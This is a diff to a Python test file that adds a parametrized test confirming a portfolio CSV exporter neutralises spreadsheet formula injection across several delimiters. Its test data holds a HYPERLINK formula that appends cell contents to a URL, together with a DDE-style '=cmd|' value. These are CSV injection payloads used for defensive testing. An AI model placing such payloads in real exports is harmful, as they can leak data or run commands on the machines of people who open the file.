@@ -7,7 +7,9 @@ from datetime import date
 from pathlib import Path
 from xml.etree import ElementTree
 
-from lexnext.portfolio import Cell, Listing, Portfolio, Row, to_csv, to_workbook
+import pytest
+
+from lexnext.portfolio import Cell, Listing, Portfolio, Row, Source, to_csv, to_workbook
 from lexnext.portfolio.report import free_name
 
 from .samples import row
@@ -55,6 +57,18 @@ def test_csv_text_cannot_become_a_formula() -> None:
     (line,) = csv.DictReader(io.StringIO(data.decode("utf-8-sig")))
     assert line["File"] == "'=cmd|x.txt"
     assert line["Parties"] == "'@SUM(A1)"
+
+
+@pytest.mark.parametrize("split", [",", ";", "\t", "|"])
+@pytest.mark.parametrize("before", [";", "; ", "\t", "\n", ';"', "|", ";\u00a0"])
+@pytest.mark.parametrize("mark", ["=", "+", "-", "@"])
+def test_csv_stays_harmless_however_it_is_split(split: str, before: str, mark: str) -> None:
+    evil = f'ended early{before}{mark}HYPERLINK("http://x?"&A1,"x");{mark}1'
+    cells = {"parties": Cell(evil, "check", (evil,), (Source(0, 9, evil),))}
+    data = to_csv(portfolio(row(f"{evil}.txt", cells=cells, problems=(evil,))))
+    for line in csv.reader(io.StringIO(data.decode("utf-8-sig"), newline=""), delimiter=split):
+        for cell in line:
+            assert not cell.strip(' \t\r\n"\u00a0').startswith(("=", "+", "-", "@"))
 
 
 def test_a_workbook_that_somebody_saved_is_kept(tmp_path: Path) -> None:
